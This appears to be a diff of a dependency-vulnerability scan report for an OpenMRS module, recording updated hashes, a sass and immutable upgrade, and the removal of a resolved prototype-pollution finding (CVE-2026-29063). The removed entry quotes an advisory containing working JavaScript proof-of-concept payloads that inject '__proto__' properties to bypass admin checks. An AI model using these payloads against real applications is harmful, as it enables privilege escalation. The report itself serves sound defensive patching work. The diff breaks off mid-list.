@@ -5,19 +5,19 @@
         "dataSource": [
 {
                 "name": "NVD API Last Checked",
-                "timestamp": "2026-11-05T18:53:12Z"
+                "timestamp": "2026-11-09T21:32:30Z"
             }
 ,{
                 "name": "NVD API Last Modified",
-                "timestamp": "2026-11-05T18:24:35Z"
+                "timestamp": "2026-11-08T16:16:37Z"
             }
 ,{
                 "name": "NVD Cache Last Checked",
-                "timestamp": "2026-11-05T18:53:12Z"
+                "timestamp": "2026-11-09T21:32:30Z"
             }
 ,{
                 "name": "NVD Cache Last Modified",
-                "timestamp": "2026-11-05T18:24:35Z"
+                "timestamp": "2026-11-08T16:16:37Z"
             }
         ]
 
@@ -25,7 +25,7 @@
     },
     "projectInfo": {
         "name": "openmrs-module-htmlformentryui",
-        "reportDate": "2026-11-06T15:41:16.483035307Z",
+        "reportDate": "2026-11-10T13:33:36.215177739Z",
         "credits": {
             "NVD": "This product uses the NVD API but is not endorsed or certified by the NVD. This report contains data retrieved from the National Vulnerability Database: https://nvd.nist.gov",
             "CISA": "This report may contain data retrieved from the CISA Known Exploited Vulnerability Catalog: https://www.cisa.gov/known-exploited-vulnerabilities-catalog",
@@ -1760,10 +1760,10 @@
         },{
             "isVirtual": true,
             "fileName": "chokidar:4.0.3",
-            "filePath": "\/github\/workspace\/omod\/package-lock.json?sass:1.87.0\/chokidar:^4.0.0"
+            "filePath": "\/github\/workspace\/omod\/package-lock.json?sass:1.99.0\/chokidar:^4.0.0"
 ,"description": "Minimal and efficient cross-platform file watching library","license": "MIT"            ,"projectReferences": [
                 "${project.artifactId}:${project.version}"
-,                "${project.artifactId}:${project.version}\/sass:1.87.0"
+,                "${project.artifactId}:${project.version}\/sass:1.99.0"
             ]
             ,"relatedDependencies": [
   {
@@ -4166,9 +4166,9 @@
             "isVirtual": false,
             "fileName": "constants.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/picomatch\/lib\/constants.js"
-,"md5": "06147d924ac790191c1764213f498e65",
-            "sha1": "fe77299a32f26e8f1c63ac2a07614f4ed7261590",
-            "sha256": "62e99d2d2b35b08df788f855f735c70eed58722f43059b50b97dfb950aafdfce"            ,"evidenceCollected": {
+,"md5": "e389ebd61b6620b0e9368ccee0b7c83d",
+            "sha1": "3dda83324bcea1b60366a9e0daa7ff7b04ed6fb8",
+            "sha256": "980225ab847a88a784f6d315557b8434f7742b2551ce20e354455c61b938c0a5"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -7249,32 +7249,32 @@
             "isVirtual": false,
             "fileName": "htmlForm.js",
             "filePath": "\/github\/workspace\/omod\/src\/main\/webapp\/resources\/scripts\/htmlForm.js"
-,"md5": "d12957d9ace03c1f2b881209eeb9c0d8",
-            "sha1": "b126f84f044ab7a42be9653ce10495a02bd10564",
-            "sha256": "d8c50371d67f5563a1191450403c1d59596fc00657aa2755038a8b4168b0b643"            ,"relatedDependencies": [
+,"md5": "f295dbb31cc94398ffc1d28b37914c00",
+            "sha1": "5d2aaee4fc1da664329e5dac369043eb433aa41c",
+            "sha256": "2f51a8185ad3921dcdbab89d5f030edeee96044e66ee058817e797f42a30e7cb"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
                     "fileName": "htmlForm.js",
                     "filePath": "\/github\/workspace\/omod\/target\/classes\/web\/module\/resources\/scripts\/htmlForm.js"
-,"sha256": "d8c50371d67f5563a1191450403c1d59596fc00657aa2755038a8b4168b0b643",
-                    "sha1": "b126f84f044ab7a42be9653ce10495a02bd10564",
-                    "md5": "d12957d9ace03c1f2b881209eeb9c0d8"
+,"sha256": "2f51a8185ad3921dcdbab89d5f030edeee96044e66ee058817e797f42a30e7cb",
+                    "sha1": "5d2aaee4fc1da664329e5dac369043eb433aa41c",
+                    "md5": "f295dbb31cc94398ffc1d28b37914c00"
                 }
  , {
                     "isVirtual": false,
                     "fileName": "htmlForm.js",
                     "filePath": "\/github\/workspace\/omod\/target\/htmlformentryui-3.4.0-SNAPSHOT\/web\/module\/resources\/scripts\/htmlForm.js"
-,"sha256": "d8c50371d67f5563a1191450403c1d59596fc00657aa2755038a8b4168b0b643",
-                    "sha1": "b126f84f044ab7a42be9653ce10495a02bd10564",
-                    "md5": "d12957d9ace03c1f2b881209eeb9c0d8"
+,"sha256": "2f51a8185ad3921dcdbab89d5f030edeee96044e66ee058817e797f42a30e7cb",
+                    "sha1": "5d2aaee4fc1da664329e5dac369043eb433aa41c",
+                    "md5": "f295dbb31cc94398ffc1d28b37914c00"
                 }
  , {
                     "isVirtual": false,
                     "fileName": "htmlformentryui-3.4.0-SNAPSHOT.jar: htmlForm.js",
                     "filePath": "\/github\/workspace\/omod\/target\/htmlformentryui-3.4.0-SNAPSHOT.jar\/web\/module\/resources\/scripts\/htmlForm.js"
-,"sha256": "d8c50371d67f5563a1191450403c1d59596fc00657aa2755038a8b4168b0b643",
-                    "sha1": "b126f84f044ab7a42be9653ce10495a02bd10564",
-                    "md5": "d12957d9ace03c1f2b881209eeb9c0d8"
+,"sha256": "2f51a8185ad3921dcdbab89d5f030edeee96044e66ee058817e797f42a30e7cb",
+                    "sha1": "5d2aaee4fc1da664329e5dac369043eb433aa41c",
+                    "md5": "f295dbb31cc94398ffc1d28b37914c00"
                 }
             ]
             ,"evidenceCollected": {
@@ -7481,16 +7481,16 @@
             "isVirtual": false,
             "fileName": "htmlformentryui-3.4.0-SNAPSHOT.jar",
             "filePath": "\/github\/workspace\/omod\/target\/htmlformentryui-3.4.0-SNAPSHOT.jar"
-,"md5": "28d6f776e1282100cccab6892ebf5ad7",
-            "sha1": "072cb784f09256b75852da94b1a48c3187fb4c8c",
-            "sha256": "f666a28494fbe23f97c2c14efd1da872c375657cb9d9ec757439d75d40492899"            ,"relatedDependencies": [
+,"md5": "b3fdb0cc7834e45c3d892d14f40332da",
+            "sha1": "4a872aeb3e71acb985e9fdef4ac17abb41f5b485",
+            "sha256": "deba9356de1e82d983377096b2df6f2bc7ddbdb41373d5a4558ee6fad5608991"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
                     "fileName": "htmlformentryui-3.4.0-SNAPSHOT-tests.jar",
                     "filePath": "\/github\/workspace\/omod\/target\/htmlformentryui-3.4.0-SNAPSHOT-tests.jar"
-,"sha256": "02c9a4752852eceb646ff4ca12e2c37a83e8b5fe040ef511751f06b28ab2bc6c",
-                    "sha1": "7093102630923bef9f79fc6217a17d890a059b57",
-                    "md5": "c8aaf636d3a965ad328dcf0e90ef8456"
+,"sha256": "56f56315794ab49cfad45d800eb276448dd590f17031e085be8b8c67664aa027",
+                    "sha1": "827ce4562a4ca67b93018ea7632799503dafa4f0",
+                    "md5": "4b86f9d6bbd7142b9a0309bfbe7531eb"
                 }
             ]
             ,"evidenceCollected": {
@@ -7664,16 +7664,16 @@
             "isVirtual": false,
             "fileName": "htmlformentryui-api-3.4.0-SNAPSHOT.jar",
             "filePath": "\/github\/workspace\/api\/target\/htmlformentryui-api-3.4.0-SNAPSHOT.jar"
-,"md5": "878a46735d003e920bc56ef506da9c1c",
-            "sha1": "15745a438bd3c91eb16a4c2ac721d50e974fdcf3",
-            "sha256": "4f632d88162c4ff2807816c13864c318e7f2f6503ff139d0b4b5d1f6ef9564c7","description": "API project for HTMLFormEntryUIFrameworkIntegration"            ,"relatedDependencies": [
+,"md5": "431bcc7678ced9ac917d0ae3015f11fc",
+            "sha1": "4e208fc8cd498fddaf9a589d24e831228c287b19",
+            "sha256": "21d31199b25aa041e8927b3c334694c8a2362aa40de99efbb66bb4af69f2dc0f","description": "API project for HTMLFormEntryUIFrameworkIntegration"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
                     "fileName": "htmlformentryui-api-3.4.0-SNAPSHOT-tests.jar",
                     "filePath": "\/github\/workspace\/api\/target\/htmlformentryui-api-3.4.0-SNAPSHOT-tests.jar"
-,"sha256": "88ba157d96c380f4869f6c00e8248a2cfcac7ae7a3747a9d2d2fde830d0597ec",
-                    "sha1": "e3479a5966ef5efbad89047839294f75388b86d8",
-                    "md5": "0e79de9cbd2a2771463729d42afa65a7",
+,"sha256": "ca1bc58bf7f73bfb878c5c666af387f7a28d9bbd0d325db5c993e0fa1dce1ecd",
+                    "sha1": "e197b74b073a9dcfa916e14b7a2a9ed6cdb02b19",
+                    "md5": "bf4e2585d4aa75cc526d442abd4fdc61",
                     "packageIds": [
                             {
                                 "id": "pkg:maven/org.openmrs.module/htmlformentryui-api@3.4.0-SNAPSHOT"
@@ -7684,9 +7684,9 @@
                     "isVirtual": false,
                     "fileName": "htmlformentryui-api-3.4.0-SNAPSHOT.jar",
                     "filePath": "\/github\/workspace\/omod\/target\/htmlformentryui-3.4.0-SNAPSHOT\/lib\/htmlformentryui-api-3.4.0-SNAPSHOT.jar"
-,"sha256": "4f632d88162c4ff2807816c13864c318e7f2f6503ff139d0b4b5d1f6ef9564c7",
-                    "sha1": "15745a438bd3c91eb16a4c2ac721d50e974fdcf3",
-                    "md5": "878a46735d003e920bc56ef506da9c1c"
+,"sha256": "21d31199b25aa041e8927b3c334694c8a2362aa40de99efbb66bb4af69f2dc0f",
+                    "sha1": "4e208fc8cd498fddaf9a589d24e831228c287b19",
+                    "md5": "431bcc7678ced9ac917d0ae3015f11fc"
                 }
             ]
             ,"evidenceCollected": {
@@ -8440,9 +8440,9 @@
             "isVirtual": false,
             "fileName": "immutable.es.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/immutable\/dist\/immutable.es.js"
-,"md5": "ad81a3c77001956aaa652c0261941dfd",
-            "sha1": "aca7b7ea4e8db5358bfbcd5158ba97ebaa36de71",
-            "sha256": "b689ef353dcf3071fc68a1e9d0261c4e15efb0934cbfb7e8ef7899e64c8a09e1"            ,"evidenceCollected": {
+,"md5": "d7159ed2d740ee15ac3ac7d909d3c7cd",
+            "sha1": "e63d37b70012101444db9d1755f5b3fe86d3b44b",
+            "sha256": "521270c998410a0c1835fc027620308acd97dc090584c44225d8d9dabb6f300c"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -8455,9 +8455,9 @@
             "isVirtual": false,
             "fileName": "immutable.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/immutable\/dist\/immutable.js"
-,"md5": "d061316c2ab57a00b8bf076d83fd1ba3",
-            "sha1": "90f2b5d94e6f29a3b09192de5b392a069b1dd465",
-            "sha256": "c5f7150e368b527a0219b63739aab4eeced36b0e2c2c2b6aaced0fddc62014e6"            ,"evidenceCollected": {
+,"md5": "813ff00e306a2c152f0baa5a9a278a4b",
+            "sha1": "564395db08ee12130ca532174d14d793613f15b4",
+            "sha256": "357518ba2cab55c9990e60550dadddb8c39108bfe44ace61809af254a34d5d54"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -8470,9 +8470,9 @@
             "isVirtual": false,
             "fileName": "immutable.min.js",
             "filePath": "\/github\/workspace\/omod\/node_modules\/immutable\/dist\/immutable.min.js"
-,"md5": "2af74cfdd00bc0ce7fad686707ffc935",
-            "sha1": "ed39d9621d8fbb869fbb8b13583d3573733fab80",
-            "sha256": "bb112c9897f6cd7aa3cc3b4ec221b170cc2212d742e7240db97f5b93bed5ee47"            ,"evidenceCollected": {
+,"md5": "292e09991bd2fa52499fa0d6048afc21",
+            "sha1": "f7bbb0df2a170cdd845c660b8bf2c00a14d0e0d3",
+            "sha256": "f28f21a8a9f0e919342cb802fd1c03b760eef495a4ad2a6ec23729094f5889dc"            ,"evidenceCollected": {
                 "vendorEvidence": [
                 ],
                 "productEvidence": [
@@ -8483,21 +8483,21 @@
 
         },{
             "isVirtual": true,
-            "fileName": "immutable:5.1.1",
-            "filePath": "\/github\/workspace\/omod\/package-lock.json?sass:1.87.0\/immutable:^5.0.2"
+            "fileName": "immutable:5.1.9",
+            "filePath": "\/github\/workspace\/omod\/package-lock.json?sass:1.99.0\/immutable:^5.1.5"
 ,"description": "Immutable Data Collections","license": "MIT"            ,"projectReferences": [
                 "${project.artifactId}:${project.version}"
-,                "${project.artifactId}:${project.version}\/sass:1.87.0"
+,                "${project.artifactId}:${project.version}\/sass:1.99.0"
             ]
             ,"relatedDependencies": [
   {
                     "isVirtual": true,
-                    "fileName": "immutable:5.1.1",
-                    "filePath": "\/github\/workspace\/omod\/package-lock.json?\/immutable:5.1.1"
+                    "fileName": "immutable:5.1.9",
+                    "filePath": "\/github\/workspace\/omod\/package-lock.json?\/immutable:5.1.9"
 ,
                     "packageIds": [
                             {
-                                "id": "pkg:npm/immutable@5.1.1"
+                                "id": "pkg:npm/immutable@5.1.9"
                             }
                     ]
                 }
@@ -8569,777 +8569,20 @@
                         "confidence": "HIGHEST",
                         "source": "package.json",
                         "name": "version",
-                        "value": "5.1.1"
+                        "value": "5.1.9"
                     }
                 ]
             }
                 ,"packages": [
                     {
-                        "id": "pkg:npm\/immutable@5.1.1"
+                        "id": "pkg:npm\/immutable@5.1.9"
 ,"confidence": "HIGHEST"                    }
             ]                ,"vulnerabilityIds": [
                 {
-                    "id": "cpe:2.3:a:immutable-js:immutable:5.1.1:*:*:*:*:*:*:*"
-,"confidence": "HIGHEST","url": "https:\/\/nvd.nist.gov\/vuln\/search#\/nvd\/home?sortOrder=3&sortDirection=2&cpeFilterMode=applicability&resultType=records&cpeName=cpe%3A2.3%3Aa%3Aimmutable-js%3Aimmutable%3A5.1.1%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A"                }
+                    "id": "cpe:2.3:a:immutable-js:immutable:5.1.9:*:*:*:*:*:*:*"
+,"confidence": "HIGHEST","url": "https:\/\/nvd.nist.gov\/vuln\/search#\/nvd\/home?sortOrder=3&sortDirection=2&cpeFilterMode=applicability&resultType=records&cpeName=cpe%3A2.3%3Aa%3Aimmutable-js%3Aimmutable%3A5.1.9%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A%3A%2A"                }
             ]
-            ,"vulnerabilities": [
- {
-                "source": "NPM",
-                "name": "GHSA-wf6x-7x77-mvgw",
-"unscored": "true", "severity" : "high",
-                    "cvssv3": {
-                        "baseScore": 9.800000190734863
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "HIGH"
-                        ,"integrityImpact": "HIGH"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "CRITICAL"
-,"version": "3.1"                    },
-                    "cwes": [
-                        "CWE-1321"                    ],
-                "description": "## Impact\n_What kind of vulnerability is it? Who is impacted?_\n\nA Prototype Pollution is possible in immutable via the mergeDeep(), mergeDeepWith(), merge(), Map.toJS(), and Map.toObject() APIs.\n\n## Affected APIs\n\n| API                                     | Notes                                                       |\n| --------------------------------------- | ----------------------------------------------------------- |\n| `mergeDeep(target, source)`              | Iterates source keys via `ObjectSeq`, assigns `merged[key]` |\n| `mergeDeepWith(merger, target, source)`  | Same code path                                              |\n| `merge(target, source)`                    | Shallow variant, same assignment logic                      |\n| `Map.toJS()`                              | `object[k] = v` in `toObject()` with no `__proto__` guard   |\n| `Map.toObject()`                            | Same `toObject()` implementation                            |\n| `Map.mergeDeep(source)`                  | When source is converted to plain object                    |\n\n\n\n## Patches\n_Has the problem been patched? What versions should users upgrade to?_\n\n| major version | patched version |\n| --- | --- |\n| 3.x | 3.8.3 |\n| 4.x | 4.3.7 |\n| 5.x | 5.1.5 |\n\n## Workarounds\n_Is there a way for users to fix or remediate the vulnerability without upgrading?_\n\n- [Validate user input](https:\/\/developer.mozilla.org\/en-US\/docs\/Web\/Security\/Attacks\/Prototype_pollution#validate_user_input)\n- [Node.js flag --disable-proto](https:\/\/developer.mozilla.org\/en-US\/docs\/Web\/Security\/Attacks\/Prototype_pollution#node.js_flag_--disable-proto)\n- [Lock down built-in objects](https:\/\/developer.mozilla.org\/en-US\/docs\/Web\/Security\/Attacks\/Prototype_pollution#lock_down_built-in_objects)\n- [Avoid lookups on the prototype](https:\/\/developer.mozilla.org\/en-US\/docs\/Web\/Security\/Attacks\/Prototype_pollution#avoid_lookups_on_the_prototype)\n- [Create JavaScript objects with null prototype](https:\/\/developer.mozilla.org\/en-US\/docs\/Web\/Security\/Attacks\/Prototype_pollution#create_javascript_objects_with_null_prototype)\n\n## Proof of Concept\n\n### PoC 1 \u2014 mergeDeep privilege escalation\n\n```javascript\n\"use strict\";\nconst { mergeDeep } = require(\"immutable\"); \/\/ v5.1.4\n\n\/\/ Simulates: app merges HTTP request body (JSON) into user profile\nconst userProfile = { id: 1, name: \"Alice\", role: \"user\" };\nconst requestBody = JSON.parse(\n  '{\"name\":\"Eve\",\"__proto__\":{\"role\":\"admin\",\"admin\":true}}',\n);\n\nconst merged = mergeDeep(userProfile, requestBody);\n\nconsole.log(\"merged.name:\", merged.name); \/\/ Eve   (updated correctly)\nconsole.log(\"merged.role:\", merged.role); \/\/ user  (own property wins)\nconsole.log(\"merged.admin:\", merged.admin); \/\/ true  \u2190 INJECTED via __proto__!\n\n\/\/ Common security checks \u2014 both bypassed:\nconst isAdminByFlag = (u) => u.admin === true;\nconst isAdminByRole = (u) => u.role === \"admin\";\nconsole.log(\"isAdminByFlag:\", isAdminByFlag(merged)); \/\/ true  \u2190 BYPASSED!\nconsole.log(\"isAdminByRole:\", isAdminByRole(merged)); \/\/ false (own role=user wins)\n\n\/\/ Stealthy: Object.keys() hides 'admin'\nconsole.log(\"Object.keys:\", Object.keys(merged)); \/\/ ['id', 'name', 'role']\n\/\/ But property lookup reveals it:\nconsole.log(\"merged.admin:\", merged.admin); \/\/ true\n```\n\n### PoC 2 \u2014 All affected APIs\n\n```javascript\n\"use strict\";\nconst { mergeDeep, mergeDeepWith, merge, Map } = require(\"immutable\");\n\nconst payload = JSON.parse('{\"__proto__\":{\"admin\":true,\"role\":\"superadmin\"}}');\n\n\/\/ 1. mergeDeep\nconst r1 = mergeDeep({ user: \"alice\" }, payload);\nconsole.log(\"mergeDeep admin:\", r1.admin); \/\/ true\n\n\/\/ 2. mergeDeepWith\nconst r2 = mergeDeepWith((a, b) => b, { user: \"alice\" }, payload);\nconsole.log(\"mergeDeepWith admin:\", r2.admin); \/\/ true\n\n\/\/ 3. merge\nconst r3 = merge({ user: \"alice\" }, payload);\nconsole.log(\"merge admin:\", r3.admin); \/\/ true\n\n\/\/ 4. Map.toJS() with __proto__ key\nconst m = Map({ user: \"alice\" }).set(\"__proto__\", { admin: true });\nconst r4 = m.toJS();\nconsole.log(\"toJS admin:\", r4.admin); \/\/ true\n\n\/\/ 5. Map.toObject() with __proto__ key\nconst m2 = Map({ user: \"alice\" }).set(\"__proto__\", { admin: true });\nconst r5 = m2.toObject();\nconsole.log(\"toObject admin:\", r5.admin); \/\/ true\n\n\/\/ 6. Nested path\nconst nested = JSON.parse('{\"profile\":{\"__proto__\":{\"admin\":true}}}');\nconst r6 = mergeDeep({ profile: { bio: \"Hello\" } }, nested);\nconsole.log(\"nested admin:\", r6.profile.admin); \/\/ true\n\n\/\/ 7. Confirm NOT global\nconsole.log(\"({}).admin:\", {}.admin); \/\/ undefined (global safe)\n```\n\n**Verified output against immutable@5.1.4:**\n\n```\nmergeDeep admin: true\nmergeDeepWith admin: true\nmerge admin: true\ntoJS admin: true\ntoObject admin: true\nnested admin: true\n({}).admin: undefined  \u2190 global Object.prototype NOT polluted\n```\n\n\n## References\n_Are there any links users can visit to find out more?_\n\n- [JavaScript prototype pollution](https:\/\/developer.mozilla.org\/en-US\/docs\/Web\/Security\/Attacks\/Prototype_pollution)",
-                "notes": "",
-                "references": [
- {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/6e2cf1cfe6137e72dfa48fc2cfa8f4d399d113f9","name": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/6e2cf1cfe6137e72dfa48fc2cfa8f4d399d113f9"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/advisories\/GHSA-wf6x-7x77-mvgw","name": "https:\/\/github.com\/advisories\/GHSA-wf6x-7x77-mvgw"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/6ed4eb626906df788b08019061b292b90bc718cb","name": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/6ed4eb626906df788b08019061b292b90bc718cb"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.5","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.5"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-wf6x-7x77-mvgw","name": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-wf6x-7x77-mvgw"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.8","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.8"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/issues\/2178","name": "https:\/\/github.com\/immutable-js\/immutable-js\/issues\/2178"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-29063","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-29063"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/16b3313fdf2c5f579f10799e22869f6909abf945","name": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/16b3313fdf2c5f579f10799e22869f6909abf945"                    }, {
-                        "source": "NPM Advisory reference: "
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.3","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.3"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:*:immutable:\\>\\=5.0.0\\<5.1.5:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }, {
-                "source": "NVD",
-                "name": "CVE-2026-29063",
-                    "severity" : "HIGH",
-                    "cvssv3": {
-                        "baseScore": 9.8
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "HIGH"
-                        ,"integrityImpact": "HIGH"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "CRITICAL"
-,"exploitabilityScore": "3.9","impactScore": "5.9","version": "3.1"                    },
-                    "cvssv4": {
-                        "vectorString": "CVSS:4.0\/AV:N\/AC:L\/AT:N\/PR:N\/UI:N\/VC:H\/VI:N\/VA:N\/SC:N\/SI:N\/SA:N\/E:X\/CR:X\/IR:X\/AR:X\/MAV:X\/MAC:X\/MAT:X\/MPR:X\/MUI:X\/MVC:X\/MVI:X\/MVA:X\/MSC:X\/MSI:X\/MSA:X\/S:X\/AU:X\/R:X\/V:X\/RE:X\/U:X"
-                        ,"source": "security-advisories@github.com"
-                        ,"type": "Secondary"
-                        ,"version": "4.0"
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"attackRequirements": "NONE"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"vulnerableSystemConfidentiality": "HIGH"
-                        ,"vulnerableSystemIntegrity": "NONE"
-                        ,"vulnerableSystemAvailability": "NONE"
-                        ,"subsequentSystemConfidentiality": "NONE"
-                        ,"subsequentSystemIntegrity": "NONE"
-                        ,"subsequentSystemAvailability": "NONE"
-                        ,"exploitMaturity": "NOT_DEFINED"
-                        ,"confidentialityRequirements": "NOT_DEFINED"
-                        ,"integrityRequirements": "NOT_DEFINED"
-                        ,"availabilityRequirements": "NOT_DEFINED"
-                        ,"modifiedAttackVector": "NOT_DEFINED"
-                        ,"modifiedAttackComplexity": "NOT_DEFINED"
-                        ,"modifiedAttackRequirements": "NOT_DEFINED"
-                        ,"modifiedPrivilegesRequired": "NOT_DEFINED"
-                        ,"modifiedUserInteraction": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemConfidentiality": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemIntegrity": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemAvailability": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemConfidentiality": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemIntegrity": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemAvailability": "NOT_DEFINED"
-                        ,"safety": "NOT_DEFINED"
-                        ,"automatable": "NOT_DEFINED"
-                        ,"recovery": "NOT_DEFINED"
-                        ,"valueDensity": "NOT_DEFINED"
-                        ,"vulnerabilityResponseEffort": "NOT_DEFINED"
-                        ,"providerUrgency": "NOT_DEFINED"
-                        ,"baseScore": 8.7
-                        ,"baseSeverity": "HIGH"
-                    },
-                    "cwes": [
-                        "CWE-1321",                        "CWE-915"                    ],
-                "description": "Immutable.js provides many Persistent Immutable data structures. Prior to versions 3.8.3, 4.3.7, and 5.1.5, Prototype Pollution is possible in immutable via the mergeDeep(), mergeDeepWith(), merge(), Map.toJS(), and Map.toObject() APIs. This issue has been patched in versions 3.8.3, 4.3.7, and 5.1.5.",
-                "notes": "",
-                "references": [
- {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6720","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6568","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.5","name": "RELEASE_NOTES"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:20034","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13826","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:27063","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:24473","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13829","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41928","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13542","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:19409","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:36621","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.8","name": "RELEASE_NOTES"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13548","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:17469","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:34049","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:21931","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:21657","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:21658","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:17598","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:9742","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:19410","name": "VENDOR_ADVISORY"                    }, {
